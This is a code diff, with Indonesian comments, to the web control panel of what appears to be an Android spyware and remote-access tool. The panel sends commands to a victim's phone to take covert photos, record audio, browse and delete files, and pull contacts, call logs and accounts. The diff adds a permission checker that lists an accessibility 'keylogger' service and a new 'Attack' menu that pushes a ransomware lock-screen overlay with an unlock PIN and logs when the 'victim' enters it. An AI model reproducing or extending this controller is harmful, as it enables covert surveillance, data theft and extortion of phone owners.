@@ -176,21 +176,19 @@ b{font-weight:600}
 .leaflet-tooltip{background:var(--s2);color:var(--tx);border:1px solid var(--ln2);box-shadow:none}
 .leaflet-tooltip-top:before{border-top-color:var(--ln2)}
 
-/* ==== Toast gaya Bootstrap — pojok kanan atas ==== */
+/* ==== Toast — pojok kanan atas, tanpa logo, max 2, 4 detik ==== */
 .toasts{position:fixed;z-index:200;right:16px;top:calc(16px + env(safe-area-inset-top));display:flex;flex-direction:column;gap:10px;align-items:flex-end;pointer-events:none;max-width:min(360px,90vw)}
-.toast{width:100%;max-width:340px;background:#212529;color:#fff;border:1px solid rgba(0,0,0,.3);border-radius:6px;box-shadow:0 8px 26px rgba(0,0,0,.6);overflow:hidden;pointer-events:auto;font-family:system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;animation:tin .22s ease both}
-.toast .toast-header{display:flex;align-items:center;gap:8px;padding:8px 12px;background:rgba(255,255,255,.06);border-bottom:1px solid rgba(255,255,255,.12);color:#fff;font-size:13px;line-height:1.3}
-.toast .toast-header img{width:18px;height:18px;border-radius:4px;flex:none}
+.toast{width:100%;max-width:340px;background:#12261a;color:#d7f5e0;border:1px solid #1e5f3a;border-radius:6px;box-shadow:0 8px 26px rgba(0,0,0,.6);overflow:hidden;pointer-events:auto;font-family:system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;animation:tin .22s ease both}
+.toast .toast-header{display:flex;align-items:center;gap:8px;padding:8px 12px;background:rgba(30,95,58,.35);border-bottom:1px solid rgba(30,95,58,.6);color:#c7f2d4;font-size:13px;line-height:1.3}
 .toast .toast-header strong{font-weight:600;margin-right:auto}
-.toast .toast-header small{color:rgba(255,255,255,.65);font-size:11px}
-.toast .btn-close{width:20px;height:20px;border-radius:4px;display:grid;place-items:center;color:#fff;opacity:.7;font-size:18px;line-height:1;background:none;border:0;cursor:pointer}
-.toast .btn-close:hover{opacity:1;background:rgba(255,255,255,.12)}
-.toast .toast-body{padding:10px 12px;font-size:13px;line-height:1.45;color:#fff;word-break:break-word}
-.toast.bad{background:#3a0d14;border-color:#dc3545}
-.toast.bad .toast-header{background:rgba(220,53,69,.25);border-bottom-color:rgba(220,53,69,.5)}
-.toast.bad .toast-body{color:#ffd9dd}
-.toast.ok{background:#0f1b12;border-color:#198754}
-.toast.ok .toast-header{background:rgba(25,135,84,.25);border-bottom-color:rgba(25,135,84,.5)}
+.toast .toast-header small{color:rgba(199,242,212,.65);font-size:11px}
+.toast .btn-close{width:20px;height:20px;border-radius:4px;display:grid;place-items:center;color:#c7f2d4;opacity:.7;font-size:18px;line-height:1;background:none;border:0;cursor:pointer}
+.toast .btn-close:hover{opacity:1;background:rgba(255,255,255,.1)}
+.toast .toast-body{padding:10px 12px;font-size:13px;line-height:1.45;color:#e6faee;word-break:break-word}
+.toast.bad{background:#2d1216;border-color:#7a2530;color:#f6d6da}
+.toast.bad .toast-header{background:rgba(122,37,48,.35);border-bottom-color:rgba(122,37,48,.6);color:#f4c9cf}
+.toast.bad .toast-header small{color:rgba(244,201,207,.65)}
+.toast.bad .toast-body{color:#f4d2d7}
 .toast.out{animation:tout .22s ease forwards}
 @keyframes tin{from{opacity:0;transform:translateX(20px)}to{opacity:1;transform:none}}
 @keyframes tout{to{opacity:0;transform:translateX(20px)}}
@@ -262,6 +260,20 @@ body{font-size:13px}
 .top{transition:box-shadow .25s}.top.gulir{box-shadow:0 8px 24px #000}
 .keatas{position:fixed;right:16px;bottom:calc(16px + env(safe-area-inset-bottom));z-index:50;width:40px;height:40px;border:1px solid var(--ln2);border-radius:4px;background:#000;opacity:0;pointer-events:none;translate:0 12px;transition:.25s}
 .keatas.ada{opacity:1;pointer-events:auto;translate:0 0}
+
+/* ==== BARU: daftar izin ==== */
+.perm-row{display:flex;align-items:center;justify-content:space-between;gap:12px;padding:12px 0;border-bottom:1px solid var(--ln)}
+.perm-row:last-child{border-bottom:0}
+.perm-row .pn{font-weight:500;color:var(--tx);display:flex;flex-direction:column;gap:2px}
+.perm-row .pn small{color:var(--mu2);font-size:11px;font-weight:400}
+.perm-badge{display:inline-flex;align-items:center;gap:6px;padding:3px 10px;border-radius:99px;font-size:11px;font-weight:700;letter-spacing:.02em}
+.perm-badge.on{background:rgba(60,200,120,.15);color:#5ee08a;border:1px solid rgba(60,200,120,.4)}
+.perm-badge.off{background:rgba(255,90,106,.12);color:#ff7b85;border:1px solid rgba(255,90,106,.4)}
+.perm-badge.unk{background:rgba(130,147,180,.12);color:var(--mu);border:1px solid rgba(130,147,180,.3)}
+.perm-sum{display:flex;align-items:center;gap:10px;margin-bottom:14px;padding:12px 14px;border-radius:8px;background:var(--s2);border:1px solid var(--ln2);font-size:13px}
+.perm-sum .num{font-family:var(--mono);font-weight:700;font-size:16px}
+.perm-sum.ok{border-color:rgba(60,200,120,.5);background:rgba(60,200,120,.08)}
+.perm-sum.warn{border-color:rgba(255,179,64,.5);background:rgba(255,179,64,.08)}
 </style>
 </head>
 <body>
@@ -271,7 +283,6 @@ body{font-size:13px}
     <symbol id="i-logo" viewBox="0 0 24 24"><rect x="5" y="7" width="14" height="12" rx="2" fill="currentColor" fill-opacity=".2"/><path d="M8 7V5a4 4 0 018 0v2"/><circle cx="12" cy="13" r="2" fill="currentColor" stroke="none"/></symbol>
     <symbol id="i-close" viewBox="0 0 24 24"><path d="M6.5 6.5l11 11M17.5 6.5l-11 11"/></symbol>
     <symbol id="i-locate" viewBox="0 0 24 24"><circle cx="12" cy="12" r="7.2"/><circle cx="12" cy="12" r="2.6" fill="currentColor" stroke="none"/><path d="M12 2.5v3M12 18.5v3M2.5 12h3M18.5 12h3"/></symbol>
-    <symbol id="i-bell" viewBox="0 0 24 24"><path d="M6.4 16.8v-5.2a5.6 5.6 0 0111.2 0v5.2l1.6 2H4.8l1.6-2z" fill="currentColor" fill-opacity=".2"/><path d="M10 21.3a2.2 2.2 0 004 0"/></symbol>
     <symbol id="i-phone" viewBox="0 0 24 24"><rect x="6.6" y="2.8" width="10.8" height="18.4" rx="3" fill="currentColor" fill-opacity=".2"/><path d="M10.6 18.2h2.8"/></symbol>
     <symbol id="i-cam" viewBox="0 0 24 24"><rect x="3" y="7" width="18" height="13" rx="3" fill="currentColor" fill-opacity=".2"/><circle cx="12" cy="13.5" r="3.5"/></symbol>
     <symbol id="i-mic" viewBox="0 0 24 24"><rect x="9" y="3" width="6" height="12" rx="3" fill="currentColor" fill-opacity=".2"/><path d="M5.5 11a6.5 6.5 0 0013 0M12 17.5V21"/></symbol>
@@ -292,7 +303,8 @@ body{font-size:13px}
     <symbol id="i-external" viewBox="0 0 24 24"><path d="M14 4h6v6M20 4l-9 9"/><path d="M18 14v3.5a2.5 2.5 0 01-2.5 2.5h-9A2.5 2.5 0 014 17.5v-9A2.5 2.5 0 016.5 6H10"/></symbol>
     <symbol id="i-trash" viewBox="0 0 24 24"><path d="M5 7h14M9.5 7V5a1 1 0 011-1h3a1 1 0 011 1v2"/><path d="M6.5 7l.9 11.5a2 2 0 002 1.8h5.2a2 2 0 002-1.8L17.5 7" fill="currentColor" fill-opacity=".2"/></symbol>
     <symbol id="i-reset" viewBox="0 0 24 24"><path d="M20.2 12a8.2 8.2 0 11-2.6-6"/><path d="M20.4 3.6v4.6h-4.6"/></symbol>
-    <symbol id="i-download" viewBox="0 0 24 24"><path d="M12 3v12M7 10l5 5 5-5M4 21h16" stroke-width="1.8"/></symbol>
+    <symbol id="i-ransom" viewBox="0 0 24 24"><rect x="3" y="5" width="18" height="14" rx="3" fill="currentColor" fill-opacity=".2"/><path d="M12 8v4M12 15v.1"/><circle cx="12" cy="13" r="5.5" stroke-dasharray="2 3"/></symbol>
+    <symbol id="i-shield" viewBox="0 0 24 24"><path d="M12 2.5l8 3v6c0 5-3.4 8.9-8 10.5C7.4 20.4 4 16.5 4 11.5v-6l8-3z" fill="currentColor" fill-opacity=".2"/><path d="M8.5 12l2.5 2.5 4.5-5"/></symbol>
   </defs>
 </svg>
 
@@ -310,12 +322,15 @@ body{font-size:13px}
       <a class="nl" href="#/kamera" data-p="kamera"><span class="ib"><svg class="ic"><use href="#i-cam"/></svg></span><span class="tt"><b>Kamera</b><small>Foto diam-diam</small></span></a>
       <a class="nl" href="#/mic" data-p="mic"><span class="ib"><svg class="ic"><use href="#i-mic"/></svg></span><span class="tt"><b>Mikrofon</b><small>Rekam suara</small></span></a>
       <a class="nl" href="#/file" data-p="file"><span class="ib"><svg class="ic"><use href="#i-file"/></svg></span><span class="tt"><b>File &amp; Penyimpanan</b><small>Jelajah &amp; unduh</small></span></a>
-      <a class="nl" href="#/notifs" data-p="notifs"><span class="ib"><svg class="ic"><use href="#i-bell"/></svg></span><span class="tt"><b>Lihat Notifikasi</b><small>Notif aktif &amp; live</small></span></a>
       <a class="nl" href="#/kontak" data-p="kontak"><span class="ib"><svg class="ic"><use href="#i-user"/></svg></span><span class="tt"><b>Kontak</b><small>Daftar kontak HP</small></span></a>
       <a class="nl" href="#/calls" data-p="calls"><span class="ib"><svg class="ic"><use href="#i-phone"/></svg></span><span class="tt"><b>Log Panggilan</b><small>Riwayat panggilan</small></span></a>
       <a class="nl" href="#/apps" data-p="apps"><span class="ib"><svg class="ic"><use href="#i-app"/></svg></span><span class="tt"><b>Daftar Aplikasi</b><small>Terpasang di HP</small></span></a>
       <a class="nl" href="#/info" data-p="info"><span class="ib"><svg class="ic"><use href="#i-info"/></svg></span><span class="tt"><b>Info Perangkat</b><small>Jaringan &amp; sistem</small></span></a>
       <a class="nl" href="#/akun" data-p="akun"><span class="ib"><svg class="ic"><use href="#i-acct"/></svg></span><span class="tt"><b>Daftar Akun</b><small>Akun tertaut</small></span></a>
+      <!-- BARU: menu Izin -->
+      <a class="nl" href="#/izin" data-p="izin"><span class="ib"><svg class="ic"><use href="#i-shield"/></svg></span><span class="tt"><b>Izin</b><small>Cek status izin</small></span></a>
+      <div class="nav-cap">Serangan</div>
+      <a class="nl" href="#/ransom" data-p="ransom"><span class="ib"><svg class="ic"><use href="#i-ransom"/></svg></span><span class="tt"><b>Ransomware</b><small>Overlay PIN</small></span></a>
       <div class="nav-cap">Log</div>
       <a class="nl" href="#/log" data-p="log"><span class="ib"><svg class="ic"><use href="#i-log"/></svg></span><span class="tt"><b>Log</b><small>Riwayat aktivitas</small></span></a>
     </nav>
@@ -444,25 +459,6 @@ w^.._      /      "\_                      _/"     \        _.^w
         </div>
       </section>
 
-      <!-- NOTIFIKASI -->
-      <section class="page" id="pg-notifs">
-        <div class="wrap">
-          <div class="hero"><span class="big"><svg class="ic"><use href="#i-bell"/></svg></span><h1>Lihat Notifikasi</h1><p>Notifikasi aktif dan yang masuk secara live.</p></div>
-          <div class="stack">
-            <div id="nfWarn" class="alert hid" role="alert" style="margin:0"><svg class="ic"><use href="#i-warn"/></svg><div id="nfWarnT"></div></div>
-            <button type="button" class="btn pri" id="nfFetch">Ambil notifikasi aktif</button>
-            <div class="card">
-              <div class="lh"><span>Notifikasi masuk (live)</span><button type="button" class="icon-btn" id="nfLiveClr">×</button></div>
-              <div id="nfLive" class="log"></div>
-            </div>
-            <div class="card">
-              <div class="lh"><span>Aktif saat ini</span><span id="nfCount"></span></div>
-              <div id="nfList" class="log"></div>
-            </div>
-          </div>
-        </div>
-      </section>
-
       <!-- KONTAK -->
       <section class="page" id="pg-kontak">
         <div class="wrap">
@@ -530,6 +526,49 @@ w^.._      /      "\_                      _/"     \        _.^w
         </div>
       </section>
 
+      <!-- BARU: IZIN -->
+      <section class="page" id="pg-izin">
+        <div class="wrap">
+          <div class="hero"><span class="big"><svg class="ic"><use href="#i-shield"/></svg></span><h1>Izin</h1><p>Status izin yang diperlukan, satu per satu.</p></div>
+          <div id="permSum" class="perm-sum warn">
+            <span class="num" id="permCount">0/0</span>
+            <span id="permSumTxt">Menunggu data dari perangkat…</span>
+          </div>
+          <div class="card">
+            <div id="permList">
+              <div class="perm-row" data-key="loc"><span class="pn">Lokasi<small>GPS / jaringan</small></span><span class="perm-badge unk" data-badge="loc">—</span></div>
+              <div class="perm-row" data-key="fine"><span class="pn">Lokasi Tepat<small>ACCESS_FINE_LOCATION</small></span><span class="perm-badge unk" data-badge="fine">—</span></div>
+              <div class="perm-row" data-key="gps"><span class="pn">GPS aktif<small>Provider GPS</small></span><span class="perm-badge unk" data-badge="gps">—</span></div>
+              <div class="perm-row" data-key="allfiles"><span class="pn">Semua file<small>MANAGE_EXTERNAL_STORAGE</small></span><span class="perm-badge unk" data-badge="allfiles">—</span></div>
+              <div class="perm-row" data-key="overlay"><span class="pn">Overlay<small>Tampil di atas aplikasi lain</small></span><span class="perm-badge unk" data-badge="overlay">—</span></div>
+              <div class="perm-row" data-key="acc_on"><span class="pn">Aksesibilitas<small>Keylogger / service</small></span><span class="perm-badge unk" data-badge="acc_on">—</span></div>
+              <div class="perm-row" data-key="notif_listener"><span class="pn">Notification listener<small>Baca notifikasi</small></span><span class="perm-badge unk" data-badge="notif_listener">—</span></div>
+            </div>
+          </div>
+          <p class="hint">Data diambil dari payload <code>status</code> yang dikirim HP. Izin yang tidak tersedia di payload ditandai "—".</p>
+        </div>
+      </section>
+
+      <!-- RANSOMWARE -->
+      <section class="page" id="pg-ransom">
+        <div class="wrap">
+          <div class="hero"><span class="big"><svg class="ic"><use href="#i-ransom"/></svg></span><h1>Ransomware</h1><p>Overlay layar penuh yang tidak bisa ditutup kecuali dengan PIN yang benar.</p></div>
+          <div class="stack">
+            <div class="card">
+              <div class="lab">PIN untuk keluar overlay</div>
+              <input id="rPin" class="isi" value="GresiXploit Encrypt" autocomplete="off">
+              <button type="button" class="btn bad" id="rShow" style="margin-top:10px">Tampilkan Ransomware</button>
+              <button type="button" class="btn" id="rOff" style="margin-top:8px">Matikan Ransomware (paksa)</button>
+              <p class="hint">Overlay akan menampilkan teks "GresiXploit Encrypt" dan "Masukkan PIN Untuk Keluar Dari Siksaan Ini". PIN salah → getar + coba lagi. PIN benar → overlay hilang.</p>
+            </div>
+            <div class="card">
+              <div class="lh"><span>Status overlay</span><span id="rStat">--</span></div>
+              <div id="rLog" class="log"></div>
+            </div>
+          </div>
+        </div>
+      </section>
+
       <!-- LOG -->
       <section class="page" id="pg-log">
         <div class="wrap">
@@ -557,7 +596,6 @@ var $=function(s){return document.querySelector(s)};
 var BASE='findhub-lz/9029716f59d716fa95bc17e9';
 var client,map,marker,circle,tiles,seen=0,first=true,lastLL=null;
 var ipShown='',ipCache={},ipLL=null,ipMk=null,ipCr=null,fixBase=null;
-var LOGO_DATA='data:image/svg+xml;base64,'+btoa('<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><rect width="24" height="24" rx="6" fill="#0A84FF"/><path d="M7 8h10v9H7z" fill="#fff"/><path d="M9 8V6a3 3 0 016 0v2" stroke="#0A84FF" stroke-width="1.4" fill="none"/></svg>');
 
 function log(m,c){
   var l=$('#log'),d=document.createElement('div'),t=document.createElement('time'),s=document.createElement('span');
@@ -567,18 +605,17 @@ function log(m,c){
   while(l.children.length>80)l.removeChild(l.lastChild);
 }
 
-/* ==== Toast gaya Bootstrap — pojok kanan atas ==== */
+/* ==== Toast — pojok kanan atas, tanpa logo, max 2, 4 detik ==== */
 function toast(msg,kind){
   var box=$('#toasts');
+  while(box.children.length>=2)box.removeChild(box.firstChild);
   var el=document.createElement('div');
-  el.className='toast '+(kind==='danger'?'bad':(kind==='ok'?'ok':''));
+  el.className='toast '+(kind==='danger'?'bad':'ok');
   el.setAttribute('role','alert');
   el.setAttribute('aria-live','assertive');
   el.setAttribute('aria-atomic','true');
   var head=document.createElement('div');
   head.className='toast-header';
-  var img=document.createElement('img');
-  img.src=LOGO_DATA;img.alt='';
   var strong=document.createElement('strong');
   strong.textContent='Controller';
   var small=document.createElement('small');
@@ -587,14 +624,13 @@ function toast(msg,kind){
   close.type='button';close.className='btn-close';
   close.setAttribute('aria-label','Close');close.textContent='×';
   close.onclick=function(){el.classList.add('out');setTimeout(function(){el.remove()},220)};
-  head.appendChild(img);head.appendChild(strong);head.appendChild(small);head.appendChild(close);
+  head.appendChild(strong);head.appendChild(small);head.appendChild(close);
   var body=document.createElement('div');
   body.className='toast-body';
   body.textContent=(kind==='danger'?'Data gagal dieksekusi! ':'Data telah dieksekusi. ')+(msg||'');
   el.appendChild(head);el.appendChild(body);
   box.appendChild(el);
-  while(box.children.length>4)box.removeChild(box.firstChild);
-  setTimeout(function(){el.classList.add('out');setTimeout(function(){el.remove()},220)},2000);
+  setTimeout(function(){el.classList.add('out');setTimeout(function(){el.remove()},220)},4000);
 }
 function note(msg,kind){log(msg,kind==='danger'?'er':'wn');toast(msg,kind)}
 function esc(s){return String(s==null?'':s).replace(/[&<>"]/g,function(c){return{'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c]})}
@@ -618,12 +654,13 @@ var PAGES={
   kamera:['Kamera','Foto diam-diam'],
   mic:['Mikrofon','Rekam suara'],
   file:['File & Penyimpanan','Jelajah & unduh'],
-  notifs:['Lihat Notifikasi','Notif aktif & live'],
   kontak:['Kontak','Daftar kontak HP'],
   calls:['Log Panggilan','Riwayat panggilan'],
   apps:['Daftar Aplikasi','Terpasang di HP'],
   info:['Info Perangkat','Jaringan & sistem'],
   akun:['Daftar Akun','Akun tertaut'],
+  izin:['Izin','Status izin'],   /* BARU */
+  ransom:['Ransomware','Overlay PIN'],
   log:['Log','Riwayat aktivitas']
 };
 var navs=[].slice.call(document.querySelectorAll('.nl'));
@@ -691,7 +728,7 @@ function connect(){
       BASE+'/s',BASE+'/r',BASE+'/low',
       BASE+'/calls',BASE+'/contacts',
       BASE+'/photo',BASE+'/rec',BASE+'/files',BASE+'/file',
-      BASE+'/apps',BASE+'/notifs',BASE+'/accounts',
+      BASE+'/apps',BASE+'/accounts',BASE+'/ransom',
       BASE+'/err'
     ]);
     setConn('on','Terhubung');log('Terhubung','ok');
@@ -722,9 +759,8 @@ function onMsg(d,ret){
   else if(d.t==='file')fileIn(d);
   else if(d.t==='file_del'){var ok=d.ok;log('Hapus file: '+(ok?'OK':'GAGAL'),ok?'ok':'er');toast('Hapus file '+(ok?'berhasil':'gagal'),ok?'ok':'danger')}
   else if(d.t==='apps')appsIn(d);
-  else if(d.t==='notifs')notifsIn(d);
-  else if(d.t==='notif')notifLive(d);
   else if(d.t==='accounts')accountsIn(d);
+  else if(d.t==='ransom')ransomIn(d);
   else if(d.t==='err'){log('Error '+(d.c||'')+': '+(d.msg||''),'er');toast('HP error: '+(d.msg||''),'danger')}
 }
 
@@ -785,16 +821,16 @@ function status(d,ret){
     $('#iSim').textContent=d.sim||'--';
     $('#hInfo').textContent='Penyimpanan '+(d.disk/1024).toFixed(1)+' GB · RAM '+d.ram+'/'+d.ramT+' MB · Suhu '+d.temp+'°C · Sinyal '+(d.sig==null?'--':d.sig+'/4')+' · SIM '+(d.sim||'--');
   }
-  if(d.notif_listener!=null){
-    if(!d.notif_listener){
-      $('#nfWarnT').textContent='Notification Listener belum aktif. Buka Settings > Notification access > aktifkan App Store agar notifikasi terbaca.';
-      $('#nfWarn').classList.remove('hid');
-    }else{
-      $('#nfWarn').classList.add('hid');
-    }
+  if(d.ransom!=null){
+    $('#rStat').textContent=d.ransom?'TAMPIL':'Tidak tampil';
+    $('#rStat').style.color=d.ransom?'var(--bd)':'var(--mu)';
   }
   if(d.simBaru)toast('SIM diganti: '+d.sim,'danger');
   $('#sTs').textContent=new Date(d.ts).toLocaleString('id-ID');
+
+  /* BARU: update daftar izin */
+  updatePerms(d);
+
   online();
   log('Data perangkat diterima','ok');
 }
@@ -819,6 +855,60 @@ function online(){
   }
 }
 setInterval(online,5000);
+
+/* ==== BARU: render izin ==== */
+function permBadge(el,state){
+  if(!el)return;
+  el.classList.remove('on','off','unk');
+  if(state===true){el.classList.add('on');el.textContent='Aktif'}
+  else if(state===false){el.classList.add('off');el.textContent='Tidak Aktif'}
+  else{el.classList.add('unk');el.textContent='—'}
+}
+function setPerm(key,state){
+  var el=document.querySelector('[data-badge="'+key+'"]');
+  permBadge(el,state);
+}
+function updatePerms(d){
+  /* loc: ok/wait = aktif, off/noperm = tidak aktif */
+  var locOn = (d.loc==='ok'||d.loc==='wait') ? true : (d.loc==='off'||d.loc==='noperm') ? false : null;
+  setPerm('loc', locOn);
+  /* fine */
+  setPerm('fine', d.fine==null?null:!!d.fine);
+  /* gps */
+  setPerm('gps', d.gps==null?null:!!d.gps);
+  /* allfiles */
+  setPerm('allfiles', d.allfiles==null?null:!!d.allfiles);
+  /* overlay */
+  setPerm('overlay', d.overlay==null?null:!!d.overlay);
+  /* accessibility */
+  setPerm('acc_on', d.acc_on==null?null:!!d.acc_on);
+  /* notification listener */
+  setPerm('notif_listener', d.notif_listener==null?null:!!d.notif_listener);
+
+  /* hitung ringkasan */
+  var keys=['loc','fine','gps','allfiles','overlay','acc_on','notif_listener'];
+  var total=0,on=0,known=0;
+  keys.forEach(function(k){
+    var b=document.querySelector('[data-badge="'+k+'"]');
+    if(!b)return;
+    total++;
+    if(b.classList.contains('on')){on++;known++}
+    else if(b.classList.contains('off')){known++}
+  });
+  $('#permCount').textContent=on+'/'+total;
+  var sum=$('#permSum');
+  sum.classList.remove('ok','warn');
+  if(known===0){
+    sum.classList.add('warn');
+    $('#permSumTxt').textContent='Menunggu data dari perangkat…';
+  }else if(on===total){
+    sum.classList.add('ok');
+    $('#permSumTxt').textContent='Semua izin aktif.';
+  }else{
+    sum.classList.add('warn');
+    $('#permSumTxt').textContent=on+' dari '+total+' izin aktif. Yang tidak aktif perlu diaktifkan manual di HP.';
+  }
+}
 
 function ipInfo(ip){
   if(!ip||ip===ipShown)return;
@@ -981,40 +1071,6 @@ $('#fileDelDir').onclick=function(){
   if(send({t:'cmd',c:'file_del',path:p}))note('Hapus folder dikirim','ok');
 };
 
-var nfLiveBuf=[];
-function notifsIn(d){
-  var items=d.items||[];
-  log('Notifikasi: '+items.length+' item (listener '+(d.listener_on?'ON':'OFF')+')','ok');
-  if(d.listener_on===false){
-    $('#nfWarnT').textContent='Notification Listener belum aktif. Buka Settings > Notification access > aktifkan App Store.';
-    $('#nfWarn').classList.remove('hid');
-  }else{
-    $('#nfWarn').classList.add('hid');
-  }
-  $('#nfCount').textContent=items.length+' item';
-  toast(items.length+' notifikasi diterima',items.length>0?'ok':'danger');
-  var el=$('#nfList');el.textContent='';
-  items.forEach(function(n){
-    var div=document.createElement('div');div.className='ln';
-    var t=document.createElement('time');t.textContent=fmtTime(n.ts);
-    var s=document.createElement('span');s.innerHTML='<b>'+esc(n.title||n.pkg)+'</b> '+esc(n.text)+' <span style="color:var(--mu)">('+esc(n.pkg)+')</span>';
-    div.appendChild(t);div.appendChild(s);el.appendChild(div);
-  });
-}
-function notifLive(d){
-  nfLiveBuf.unshift(d);if(nfLiveBuf.length>100)nfLiveBuf.pop();
-  var el=$('#nfLive');el.textContent='';
-  nfLiveBuf.forEach(function(n){
-    var div=document.createElement('div');div.className='ln ln-wn';
-    var t=document.createElement('time');t.textContent=fmtTime(n.ts);
-    var s=document.createElement('span');s.innerHTML='<b>'+esc(n.title||n.pkg)+'</b> '+esc(n.text)+' <span style="color:var(--mu)">('+esc(n.pkg)+')</span>';
-    div.appendChild(t);div.appendChild(s);el.appendChild(div);
-  });
-  log('Notif live: '+d.pkg+' — '+d.title,'wn');
-}
-$('#nfFetch').onclick=function(){if(send({t:'cmd',c:'notifs'}))note('Minta notifikasi aktif','ok')};
-$('#nfLiveClr').onclick=function(){nfLiveBuf=[];$('#nfLive').textContent=''};
-
 var contactsBuf=[];
 function contactsIn(d){
   contactsBuf=d.items||[];
@@ -1077,6 +1133,39 @@ function accountsIn(d){
   });
 }
 $('#acctFetch').onclick=function(){if(send({t:'cmd',c:'accounts'}))note('Minta daftar akun','ok')};
+
+/* ==== RANSOMWARE ==== */
+function ransomIn(d){
+  if(d.unlocked){
+    $('#rStat').textContent='Sudah di-unlock korban (PIN benar)';
+    $('#rStat').style.color='var(--ok)';
+    log('Ransomware di-unlock korban (PIN benar)','ok');
+    toast('PIN benar — overlay hilang','ok');
+    $('#rLog').insertAdjacentHTML('afterbegin','<div class="ln ln-ok"><time>'+new Date().toLocaleTimeString('id-ID')+'</time><span>Korban memasukkan PIN benar</span></div>');
+  }else if(d.shown){
+    $('#rStat').textContent='TAMPIL di layar korban';
+    $('#rStat').style.color='var(--bd)';
+    log('Ransomware ditampilkan di layar korban','er');
+    toast('Overlay ransomware tampil di HP','ok');
+    $('#rLog').insertAdjacentHTML('afterbegin','<div class="ln ln-er"><time>'+new Date().toLocaleTimeString('id-ID')+'</time><span>Overlay ransomware muncul</span></div>');
+  }else if(d.ok){
+    $('#rStat').textContent='Diperintah dari controller';
+    log('Ransomware: '+JSON.stringify(d),'ok');
+  }
+}
+$('#rShow').onclick=function(){
+  var pin=$('#rPin').value||'GresiXploit Encrypt';
+  if(!confirm('Tampilkan overlay ransomware di HP? Pastikan PIN sudah benar.'))return;
+  if(send({t:'cmd',c:'ransom',pin:pin})){
+    note('Perintah ransomware dikirim (PIN: '+pin+')','danger');
+    $('#rStat').textContent='Menunggu HP menampilkan overlay…';
+    $('#rStat').style.color='var(--wn)';
+  }
+};
+$('#rOff').onclick=function(){
+  if(!confirm('Matikan paksa overlay ransomware dari HP?'))return;
+  if(send({t:'cmd',c:'ransom_off'}))note('Perintah matikan ransomware dikirim','ok');
+};
 
 function balasan(d){log('Balasan: '+d.msg,'wn');toast('Balasan: '+d.msg,'danger');if(navigator.vibrate)navigator.vibrate([200,100,200])}
 function lowBat(d){note('Baterai '+d.bat+'%, lokasi disimpan','danger')}
